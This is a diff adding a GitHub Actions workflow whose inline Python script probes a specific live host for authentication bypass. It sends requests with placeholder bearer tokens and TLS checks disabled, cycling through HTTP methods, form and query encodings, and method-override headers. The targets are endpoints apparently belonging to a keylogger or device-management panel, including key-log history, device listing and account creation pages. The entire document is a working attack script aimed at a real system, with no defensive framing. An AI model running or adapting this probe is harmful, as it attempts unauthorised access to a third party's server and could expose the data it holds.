@@ -1,0 +1,39 @@
+name: consolemethods
+on: workflow_dispatch
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    timeout-minutes: 10
+    steps:
+      - name: method and query auth bypass probes
+        run: |
+          python3 - <<'PY'
+          import requests,urllib3,json
+          urllib3.disable_warnings(); A='https://wss.aipopo.click'; H={'User-Agent':'Mozilla/5.0'}
+          def out(tag,r): print(tag,r.status_code,len(r.content),r.headers.get('content-type'),repr(r.text[:900]),flush=True)
+          tests=[
+           ('/api/EaodAllDevices.php',{'token':'x','page':1,'pageSize':2}),
+           ('/api/GetKeylogHistory.php',{'token':'x','phone_id':1,'limit':2,'offset':0}),
+           ('/private/createacc.php',{'action':'list','token':'x'}),
+           ('/private/Eaod91328.php',{'email':'x','token':'x','subcom':'load'}),
+           ('/private/Eaod45071.php',{'email':'x','token':'x','type':'listico'}),
+           ('/private/Eaod36921.php',{'email':'x','token':'x','subcom':'build'}),
+          ]
+          for ep,data in tests:
+            for meth in ['get','put','patch','delete','options','head']:
+              try:
+                r=getattr(requests,meth)(A+ep,params=data,headers={**H,'Authorization':'Bearer x'},timeout=12,verify=False)
+                out('Q '+meth+' '+ep,r)
+              except Exception as e: print('QERR',meth,ep,repr(e),flush=True)
+            for meth in ['post','put','patch']:
+              try:
+                r=getattr(requests,meth)(A+ep,data=data,headers={**H,'Authorization':'Bearer x'},timeout=12,verify=False)
+                out('F '+meth+' '+ep,r)
+              except Exception as e: print('FERR',meth,ep,repr(e),flush=True)
+            # method override and content-type confusion
+            for override in ['GET','HEAD','OPTIONS']:
+              try:
+                rr=requests.post(A+ep,params=data,headers={**H,'X-HTTP-Method-Override':override,'Authorization':'Bearer x'},timeout=12,verify=False)
+                out('OV '+override+' '+ep,rr)
+              except Exception as e: print('OVERR',override,ep,repr(e),flush=True)
+          PY
